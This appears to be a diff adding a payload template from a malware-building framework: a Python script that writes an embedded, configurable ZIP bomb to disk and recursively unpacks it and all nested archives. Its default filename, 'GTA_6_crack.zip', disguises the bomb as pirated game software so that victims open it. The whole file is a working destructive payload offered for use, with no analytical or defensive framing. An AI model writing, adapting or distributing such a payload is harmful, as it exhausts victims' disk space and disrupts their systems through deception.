@@ -1,0 +1,44 @@
+#!name##PyZipBomb
+#!itemType##payload
+#!info##A Python script containing a ZIP bomb. When run, it extracts the ZIP bomb and begins to unpack it along with all its sub-archives.
+#!lang##python
+#!itemTags##LW##PyS
+#!modProcess##BUILD_CODE
+#!wormTool##_PY_ZIPBOMB##ZipBomb
+#!wormToolA##_PY_ZIPBOMB##0
+#!Var##PZB_dummy##64##Size of dummy file in megabytes##int
+#!Var##PZB_dummy_no##1##Number of dummy files in single archive##int
+#!Var##PZB_count##8##Number of zip archive##int
+#!Var##PZB_depth##1##Archive depth. This number specifies the number of archives nested within archives, and so on. This parameter increases the target number of files exponentially.
+#!Var##PZB_dname##dummy##Dummy name file. File name within the archive.##str
+#!Var##PZB_mname##GTA_6_crack.zip##Name of master ZIP archive##str
+#!Var##PZB_pname##gta_6_crack##Name of part ZIP archive##str
+#!pyImportHold##True    
+#!payloadCodeWrite##False
+
+{% set _ = _PY_ZIPBOMB.setup(0, depth=PZB_depth, dummy_size=PZB_dummy, dummy_count=PZB_dummy_no, zip_count=PZB_count, zip_name=PZB_mname, part_name=PZB_pname) %}
+{% set _ = _PY_ZIPBOMB.build_basic_bomb() %}
+
+import os
+import zipfile
+import base64
+
+
+def Detonator():
+    fpath = "./{{PZB_mname}}"
+    zip_bomb = base64.b64decode({{pyTOOL.encodeBase64(_PY_ZIPBOMB.ZIP_BOMB)}})
+    with open(fpath, "wb") as file:
+        file.write(zip_bomb)
+    def unpackAll(fpath, target, counter):
+        with zipfile.ZipFile(fpath) as zf:
+            zf.extractall(target)
+            names = zf.namelist()
+        for item in names:
+            item_path = os.path.join(target, item)
+            if zipfile.is_zipfile(item_path):
+                unpackAll(item_path, os.path.join(target, str(counter)), counter)
+                counter += 1
+    c = 0
+    unpackAll(fpath, "./", c)
+
+Detonator()
